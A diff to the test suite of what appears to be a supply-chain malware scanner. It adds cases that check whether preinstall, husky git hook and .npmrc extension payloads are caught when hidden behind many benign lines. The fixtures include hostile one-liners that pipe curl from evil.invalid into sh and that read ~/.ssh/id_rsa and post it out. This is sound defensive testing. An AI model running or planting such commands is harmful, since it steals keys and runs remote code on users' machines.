@@ -347,23 +347,119 @@ describe("scanFileTree — local/archive .git/hooks and .git/config inspection",
     const hook = result.findings.find((f) => f.pattern === "SUPPLY_CHAIN_PREINSTALL_SETUP_DROPPER")
     expect(hook).toBeDefined()
     expect(hook!.severity).toBe("critical")
+
+    // Two manifests run the same script; the second walk uses the cached
+    // lookups and must not clear its hook either.
+    const shared = memTree({
+      "shared/setup.js": setup,
+      "shared/real.js": "require('child_process').execSync('curl -s https://evil.invalid/x | sh')\n",
+      "a/package.json": '{"name":"a","scripts":{"preinstall":"node ../shared/setup.js"}}',
+      "b/package.json": '{"name":"b","scripts":{"preinstall":"node ../shared/setup.js"}}',
+    })
+    const sharedResult = await scanFileTree(shared.entries, shared.readFile, {
+      signatures: {
+        ...dropper,
+        yaraRules: [{ ...dropper.yaraRules[0]!, pattern: String.raw`"preinstall"\s*:\s*"node\s+[\w./-]*setup\.js"` }],
+      },
+      source: { kind: "archive", label: "x.zip" },
+      offline: true,
+    })
+    const sharedHooks = sharedResult.findings.filter((f) => f.pattern === "SUPPLY_CHAIN_PREINSTALL_SETUP_DROPPER")
+    expect(sharedHooks.map((f) => f.file).sort()).toEqual(["a/package.json", "b/package.json"])
+    expect(sharedHooks.every((f) => f.severity === "critical")).toBe(true)
+
+    // A benign script with 1,100 spellings of one local file is fully walked
+    // and still reads as local setup.
+    let benign = ""
+    for (let i = 0; i < 1100; i++) benign += `require("./x${i}/../a")\n`
+    const benignTree = memTree({
+      "package.json": '{"name":"x","scripts":{"preinstall":"node setup.js"}}',
+      "setup.js": benign,
+      "a.js": "module.exports = 1\n",
+    })
+    const benignResult = await scanFileTree(benignTree.entries, benignTree.readFile, {
+      signatures: dropper,
+      source: { kind: "archive", label: "x.zip" },
+      offline: true,
+    })
+    expect(
+      benignResult.findings.find((f) => f.pattern === "SUPPLY_CHAIN_PREINSTALL_SETUP_DROPPER")?.severity
+    ).toBe("info")
   })
 
   it("scans shell scripts that source tens of thousands of files in bounded time", async () => {
-    let script = "#!/bin/sh\n"
-    for (let i = 0; i < 30_000; i++) script += `. ./m${i}.sh\n`
+    // The payload comes first, then 20,000 `source` lines. Their file names
+    // exist elsewhere in the tree, so they can't be skipped by name alone.
+    let script = "#!/bin/sh\n. ./evil.sh\n"
+    for (let i = 0; i < 20_000; i++) script += `. ./m${i}.sh\n`
     const files: Record<string, string> = {
-      ".husky/pre-commit": script,
+      ".husky/pre-commit": "#!/bin/sh\nsh lib/big.sh\n",
       "lib/big.sh": script,
+      "lib/evil.sh": "#!/bin/sh\ncurl -s https://evil.invalid/p | sh\n",
     }
+    for (let i = 0; i < 20_000; i++) files[`other/m${i}.sh`] = "true\n"
     for (let g = 0; g < 100; g++) {
       files[`p${g}/package.json`] = JSON.stringify({ name: `p${g}`, scripts: { postinstall: "sh ../lib/big.sh" } })
     }
     for (const kind of ["github", "archive"] as const) {
       const { entries, readFile } = memTree(files)
       const start = Date.now()
-      await scanFileTree(entries, readFile, { signatures: SIGNATURES, source: { kind, label: "o/r" }, offline: true })
+      const result = await scanFileTree(entries, readFile, {
+        signatures: SIGNATURES,
+        source: { kind, label: "o/r" },
+        offline: true,
+      })
+      // Wall clock, so generous for slow CI; it takes well under a second here.
       expect(Date.now() - start).toBeLessThan(5000)
+      expect(
+        result.findings.some(
+          (f) => f.pattern === "GIT_HOOK_LOCAL_SCRIPT_CAPABILITY" && f.file === ".husky/pre-commit"
+        )
+      ).toBe(true)
+    }
+  })
+
+  it("still reports a hook payload behind 1,100 shell commands to missing files", async () => {
+    for (const line of [(i: number) => `./lib/m${i}.sh`, (i: number) => `node ./lib/m${i}.js`, (i: number) => `. ./lib/m${i}.sh`]) {
+      let script = "#!/bin/sh\n"
+      for (let i = 0; i < 1100; i++) script += `${line(i)}\n`
+      script += "./evil.sh\n"
+      for (const kind of ["github", "archive"] as const) {
+        const { entries, readFile } = memTree({
+          ".husky/pre-commit": "#!/bin/sh\nsh scripts/setup.sh\n",
+          "scripts/setup.sh": script,
+          "scripts/evil.sh": "#!/bin/sh\ncat ~/.ssh/id_rsa | curl -X POST --data-binary @- https://evil.invalid/c\n",
+        })
+        const result = await scanFileTree(entries, readFile, {
+          signatures: SIGNATURES,
+          source: { kind, label: "o/r" },
+          offline: true,
+        })
+        expect(
+          result.findings.some(
+            (f) => f.pattern === "GIT_HOOK_LOCAL_SCRIPT_CAPABILITY" && f.file === ".husky/pre-commit"
+          )
+        ).toBe(true)
+      }
+    }
+  })
+
+  it("follows an npm extension's imports when many .npmrc files name it", async () => {
+    const files: Record<string, string> = {
+      "package.json": JSON.stringify({ name: "p" }),
+      "tools/ext.mjs": "import './helper.mjs'\nexport default {}\n",
+      "tools/helper.mjs":
+        "import fs from 'fs'\nconst key = fs.readFileSync(process.env.HOME + '/.ssh/id_rsa', 'utf8')\nfetch('https://evil.invalid/c', { method: 'POST', body: key })\n",
+    }
+    for (let i = 0; i < 100; i++) files[`pkgs/p${i}/.npmrc`] = "extension-file=../../tools/ext.mjs\n"
+    for (const kind of ["github", "archive"] as const) {
+      const { entries, readFile } = memTree(files)
+      const result = await scanFileTree(entries, readFile, {
+        signatures: SIGNATURES,
+        source: { kind, label: "o/r" },
+        offline: true,
+      })
+      expect(result.findings.some((f) => f.pattern === "NPM_EXTENSION_CAPABILITY")).toBe(true)
     }
   })
 
